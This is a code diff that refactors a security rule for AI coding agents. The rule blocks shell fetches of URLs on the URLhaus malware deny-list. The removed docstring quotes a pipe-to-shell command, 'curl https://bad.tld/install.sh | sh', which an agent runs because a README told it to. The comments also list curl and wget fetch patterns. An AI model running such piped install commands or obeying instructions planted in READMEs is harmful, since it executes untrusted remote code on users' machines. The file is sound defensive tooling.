@@ -1,80 +1,11 @@
-"""Rule: block ``curl/wget/fetch`` to known-malicious URLs (URLhaus).
-
-Hybrid rule (Phase 19, security pack). Catches the common AI-coding
-incident pattern of "agent runs ``curl https://bad.tld/install.sh | sh``
-because a README told it to." The URLhaus deny-list is sourced live
-from abuse.ch and refreshed at most every 60 minutes (per the
-``malicious-urls`` cloud feed's 1h TTL).
-
-Self-degrading: when AgentChute isn't configured, the rule is a no-op.
-
-Match strategy: prefix-match. The deny-list URLs include scheme + host
-+ path (URLhaus reports include the actual exploit URL). We compare
-the URL extracted from the bash command against the deny-list using
-prefix-match — so an attacker who appends `?foo=bar` doesn't slip past.
-
-Performance: the `malicious-urls` feed can be ~2K URLs in the recent
-view, ~1M in the full view. To keep PreToolUse fast even on the
-full-view case, we build a host-indexed dict on first use within a
-process and look up by host before doing the prefix-match pass.
-"""
-
 from __future__ import annotations
 
-import logging
-import re
 from typing import Any
-from urllib.parse import urlparse
 
+from agentlint import feeds
 from agentlint.models import HookEvent, Rule, RuleContext, Severity, Violation
-
-logger = logging.getLogger("agentlint.security.no_malicious_url_fetch")
-
-
-# URL extraction. We capture URLs that appear as args to the most common
-# fetch verbs. Conservative: we only flag URLs explicitly passed to a
-# fetch command, not URLs incidentally mentioned in echo'd strings or
-# comments.
-#
-# Patterns:
-#   curl <url>           curl --header ... <url>
-#   wget <url>           wget -O foo <url>
-#   fetch <url>          (BSD)
-#   http <url>           (httpie — `http GET <url>`)
-#   pip install <url>    (URL-as-package)
-#   git clone <url>
-_URL_RE = re.compile(
-    r"https?://[^\s\"'`)>]+",
-)
-
-_FETCH_VERBS = re.compile(
-    r"\b(?:curl|wget|fetch|http|httpie|axel|aria2c)\b",
-    re.IGNORECASE,
-)
-
-
-def _extract_fetch_urls(command: str) -> list[str]:
-    """Return URLs that appear in a fetch-like bash invocation.
-
-    Strategy:
-      1. If the command doesn't look like a fetch verb invocation,
-         skip — the URL might be in an echo string and we don't want
-         false positives.
-      2. Otherwise, extract every http(s) URL in the command.
-    """
-    if not command:
-        return []
-    if not _FETCH_VERBS.search(command):
-        return []
-    urls = _URL_RE.findall(command)
-    # Strip trailing punctuation that's not part of a URL.
-    cleaned: list[str] = []
-    for u in urls:
-        u = u.rstrip(".,;:")
-        if u:
-            cleaned.append(u)
-    return cleaned
-
+from agentlint.packs.security.fetch_urls import extract_fetch_urls as _extract_fetch_urls
+from agentlint.packs.security.fetch_urls import fetch_target
 
 # Process-level memoization. Keep the source list object itself so Python cannot
 # reuse a stale object id after an old feed list is garbage-collected.
@@ -86,13 +17,9 @@ def _build_index(urls: list[str]) -> dict[str, list[str]]:
     host before the prefix-match pass."""
     out: dict[str, list[str]] = {}
     for u in urls:
-        try:
-            host = (urlparse(u).netloc or "").lower()
-        except ValueError:
-            continue
-        if not host:
-            continue
-        out.setdefault(host, []).append(u.lower())
+        target = fetch_target(u)
+        if target:
+            out.setdefault(target.netloc, []).append(target.geturl().lower())
     return out
 
 
@@ -110,19 +37,11 @@ def _matches_denylist(url: str, urls: list[str]) -> str | None:
         _index_cache = (urls, _build_index(urls))
     index = _index_cache[1]
 
-    try:
-        parsed = urlparse(url)
-    except ValueError:
+    target = fetch_target(url)
+    if not target:
         return None
-    host = (parsed.netloc or "").lower()
-    if not host:
-        return None
-
-    candidates = index.get(host)
-    if not candidates:
-        return None
-
-    url_lower = url.lower()
+    candidates = index.get(target.netloc, [])
+    url_lower = target.geturl().lower()
     for entry in candidates:
         if url_lower.startswith(entry):
             return entry
@@ -130,10 +49,7 @@ def _matches_denylist(url: str, urls: list[str]) -> str | None:
 
 
 class NoMaliciousUrlFetch(Rule):
-    """Block fetches of URLs on the URLhaus deny-list.
-
-    Self-degrades to no-op when AgentChute isn't configured.
-    """
+    """Block fetches of URLs on the URLhaus deny-list."""
 
     id = "no-malicious-url-fetch"
     description = "Blocks URL requests that match the locally cached URLhaus list."
@@ -153,12 +69,7 @@ class NoMaliciousUrlFetch(Rule):
         if not urls_in_cmd:
             return []
 
-        try:
-            from agentlint.agentchute import cloud_feed
-        except ImportError:
-            return []
-
-        feed_data: Any = cloud_feed.get("malicious-urls", default={"urls": []}, allow_network=False)
+        feed_data: Any = feeds.get("malicious-urls", default={"urls": []})
         if not isinstance(feed_data, dict):
             return []
         denylist: list[str] = feed_data.get("urls") or []
@@ -170,10 +81,11 @@ class NoMaliciousUrlFetch(Rule):
             match = _matches_denylist(url, denylist)
             if match is None:
                 continue
+            target = fetch_target(match)
             violations.append(
                 Violation(
                     rule_id=self.id,
-                    message=(f"Fetch of {url} blocked — matches URLhaus deny-list entry {match}"),
+                    message=f"Fetch from {target.hostname if target else 'this host'} blocked by the URLhaus deny-list.",
                     severity=self.severity,
                     suggestion=(
                         "URLhaus has flagged this URL as malicious. "
